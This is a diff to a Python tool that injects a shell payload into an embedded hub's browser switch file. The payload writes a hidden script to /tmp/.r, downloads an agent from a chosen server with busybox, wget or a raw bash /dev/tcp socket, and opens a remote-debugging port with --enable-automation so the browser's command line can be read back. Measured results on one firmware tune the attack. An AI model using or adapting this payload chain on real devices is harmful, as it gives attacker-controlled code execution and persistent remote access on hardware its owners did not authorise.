@@ -14,6 +14,7 @@ itself) and then execs the real GUI binary so the hub's browser keeps running.
 """
 import json
 import os
+import re
 import socket
 import sys
 import threading
@@ -48,6 +49,12 @@ AGENT_SRC = None   # resolved through blobs.path("hub", "agent.py")
 # anything the script can do instead - the script has no limit at all.
 SWITCH_LIMIT = 600
 
+# The one switch that answers the only question that matters on firmware
+# nothing is known about: what the launcher really put on the browser's
+# command line. `Browser.getBrowserCommandLine` refuses without it. It is not
+# a payload hook, it executes nothing, and it leaves nothing behind.
+AUTOMATION = "--enable-automation"
+
 SCRIPT_PATH = "/tmp/.r"
 # Where the download's own complaint lands. Six characters of redirection buy
 # the difference between "nothing came back" and the unit saying
@@ -78,7 +85,12 @@ SHELL_RAN = "s"
 # non-interactive shell, and this shell still has to exec the browser.
 FETCHERS = {
     "busybox": "busybox wget -qO%(out)s %(url)s",
+    # The same two by absolute path, for a firmware whose PATH does not reach
+    # them. Measured on K0008009: busybox is /bin/busybox with no
+    # /usr/bin/busybox, wget is /usr/bin/wget, and there is no curl at all.
+    "bbpath": "/bin/busybox wget -qO%(out)s %(url)s",
     "wget": "http_proxy= wget -qO%(out)s %(url)s",
+    "wgetpath": "http_proxy= /usr/bin/wget -qO%(out)s %(url)s",
     "shell": ("(exec 3<>/dev/tcp/%(host)s/%(port)d;echo GET %(path)s>&3"
               ";cat<&3)>%(out)s"),
     "curl": "curl -sko%(out)s %(url)s",
@@ -87,6 +99,14 @@ FETCHERS = {
     "python": ("python3 -c \"import sys,urllib.request as u;"
                "open(sys.argv[1],'wb').write(u.urlopen(sys.argv[2]).read())\""
                " %(out)s %(url)s"),
+    # Nothing on the unit at all: /bin/sh is bash on both firmware
+    # generations, so bash opens the socket itself. The subshell-free form, for
+    # the switch file, where a `(` cut in half by a truncating firmware would
+    # take the whole line with it. A redirection that cannot connect exits this
+    # shell, which the EXIT trap then turns into the handoff back to the
+    # browser - so this can only ever be the last thing tried.
+    "devtcp": ("exec 3<>/dev/tcp/%(host)s/%(port)d;echo GET %(path)s>&3"
+               ";cat<&3>%(out)s"),
 }
 # The ones the default chain uses, tried in turn. There is room for them: the
 # switch file has no length limit (see SWITCH_LIMIT), so the payload does not
@@ -98,8 +118,11 @@ FETCHERS = {
 # worse off than before. Measured: a payload cut inside a group ran nothing at
 # all, not even the `echo` before it. So the chain is brace-free, paren-free
 # and quote-free, and a cut in it costs only the download.
-CHAIN = ("busybox", "wget")
+CHAIN = ("busybox", "bbpath", "wget", "wgetpath")
 FETCH_ORDER = ("chain",) + tuple(FETCHERS)
+# Ways that must not go in a chain or a shell function: they exit the shell
+# when they fail instead of returning, so nothing after them runs.
+EXITS_ON_FAIL = ("devtcp",)
 
 
 # The ways of getting the hub's browser to run a shell, in the order a run
@@ -247,7 +270,8 @@ def payload(server, port, cdp_port=9222, gui=BROWSER_BINARY, flag_path=FLAG_PATH
     switches = [sw % {"flag": flag_path}
                 for sw in tuple(spec["need"]) + tuple(spec["nice"])]
     if cdp_port:
-        switches.insert(0, "--remote-debugging-port=%d" % cdp_port)
+        switches.insert(0, "--remote-debugging-port=%d %s"
+                        % (cdp_port, AUTOMATION))
     out = "%s ;%s;" % (" ".join(switches), script)
     if len(out) > SWITCH_LIMIT:
         raise ValueError(
@@ -274,7 +298,7 @@ def run_script(server, port, agent_path=AGENT_PATH, browser=BROWSER_BINARY):
     ways = "\n".join(
         "  %s && [ -s \"$1\" ] && return 0"
         % fetch_command(n, server, port, out='"$1"', path='"$2"')
-        for n in FETCH_ORDER if n != "chain")
+        for n in FETCH_ORDER if n != "chain" and n not in EXITS_ON_FAIL)
     return "\n".join([
         "#!/bin/sh",
         "get() {",
@@ -336,7 +360,9 @@ def looks_like_payload(text):
 
 def plain_switches(cdp_port=9222):
     """What to leave behind instead of the payload. Empty string means none."""
-    return "--remote-debugging-port=%d" % cdp_port if cdp_port else ""
+    if not cdp_port:
+        return ""
+    return "--remote-debugging-port=%d %s" % (cdp_port, AUTOMATION)
 
 
 def local_ip(peer):
@@ -444,6 +470,21 @@ def browser_command_line(host, cdp_port=9222, timeout=8.0):
 
     Read-only, over the debugging port that is already open.
     """
+    args = browser_argv(host, cdp_port, timeout)[0]
+    return " ".join(args) if args else None
+
+
+def browser_argv(host, cdp_port=9222, timeout=8.0):
+    """(the browser's own argv as a list, why not) - one of the two is None.
+
+    Separate from the line above because the reason is worth having: a build
+    with no such method and a build that wants `--enable-automation` both
+    answer "no", and only one of them is worth doing anything about.
+
+    Measured on K0008009: with `--enable-automation` in the switch file this
+    returns the launcher's switches, CEF's, and ours at the end - on the
+    browser's own websocket, which answers with no renderer alive.
+    """
     import json as _json
     import urllib.request
     from . import dapi
@@ -453,45 +494,90 @@ def browser_command_line(host, cdp_port=9222, timeout=8.0):
                                     timeout=timeout) as f:
             ws = _json.loads(f.read().decode("utf-8", "replace")).get(
                 "webSocketDebuggerUrl") or ""
-    except Exception:
-        return None
+    except Exception as e:
+        return None, "nothing answered on tcp/%d (%s)" % (cdp_port, str(e)[:80])
     if "/devtools/" not in ws:
-        return None
+        return None, "the debugging port named no browser websocket"
     sock = None
+    why = None
     try:
         sock = dapi._Socket(host, cdp_port, False, timeout,
                             path=ws[ws.index("/devtools/"):])
-        for i, method in enumerate(("Browser.getBrowserCommandLine",
-                                    "SystemInfo.getProcessInfo"), start=1):
-            sock.send(_json.dumps({"id": i, "method": method}))
-            for _ in range(8):
-                reply = sock.recv()
-                if reply is None:
-                    break
-                try:
-                    msg = _json.loads(reply)
-                except ValueError:
-                    continue
-                if msg.get("id") != i:
-                    continue
-                if "error" in msg:
-                    break
-                got = msg.get("result") or {}
-                args = got.get("arguments")
-                if args:
-                    return " ".join(args)
-                if got:
-                    return _json.dumps(got)[:1000]
+        sock.send(_json.dumps({"id": 1, "method": "Browser.getBrowserCommandLine"}))
+        for _ in range(8):
+            reply = sock.recv()
+            if reply is None:
                 break
-        return None
-    except Exception:
-        return None
+            try:
+                msg = _json.loads(reply)
+            except ValueError:
+                continue
+            if msg.get("id") != 1:
+                continue
+            if "error" in msg:
+                why = (msg["error"].get("message")
+                       or _json.dumps(msg["error"]))[:200]
+                break
+            args = (msg.get("result") or {}).get("arguments")
+            if args:
+                return list(args), None
+            why = "the browser answered with no arguments"
+            break
+        return None, why or "the browser never answered"
+    except Exception as e:
+        return None, str(e)[:120]
     finally:
         try:
             if sock:
                 sock.close()
         except Exception:
             pass
+
+
+# One switch out of the switch file, with a quoted value held together - the
+# tokens the launcher is meant to produce, which is what the argv is compared
+# against. Splitting on whitespace instead breaks the one token the comparison
+# exists for.
+SWITCH_IN_FILE = re.compile(
+    r"""--[A-Za-z0-9-]+(?:=(?:'[^']*'|"[^"]*"|[^\s;]*))?""")
+
+
+def how_it_split(stored, argv):
+    """What the launcher did to the switch string, out of the argv it made.
+
+    The question every quoted shape rests on, answered by comparison instead
+    of by whether a renderer lived. `stored` is what the switch file holds,
+    `argv` the browser's own argv as a list - the boundaries between arguments
+    are the whole point, so a joined string will not do.
+
+    Returns [(token, verdict)] for the switches in `stored`:
+
+        whole     one argument, quotes taken off: the shape works here
+        quoted    one argument with its quotes still on, so the program named
+                  inside it does not exist and every child through it dies
+        split     the quotes were dropped and the value became two arguments,
+                  so the switch kept only its first word
+        missing   it never reached the browser at all
+    """
+    if not stored or not argv:
+        return []
+    head = stored.split(" ;", 1)[0]
+    out = []
+    for tok in SWITCH_IN_FILE.findall(head):
+        bare = tok.replace("'", "").replace('"', "")
+        first = bare.split(" ", 1)[0]
+        if bare in argv:
+            verdict = "whole"
+        elif tok in argv or tok.split(" ", 1)[0] in argv:
+            # kept as one argument, or kept and then split on the space: both
+            # name a program that is not there, and both kill every child
+            verdict = "quoted"
+        elif first in argv:
+            verdict = "whole" if first == bare else "split"
+        else:
+            verdict = "missing"
+        out.append((tok, verdict))
+    return out
 
 
 def browser_answers(host, cdp_port=9222, timeout=5.0):
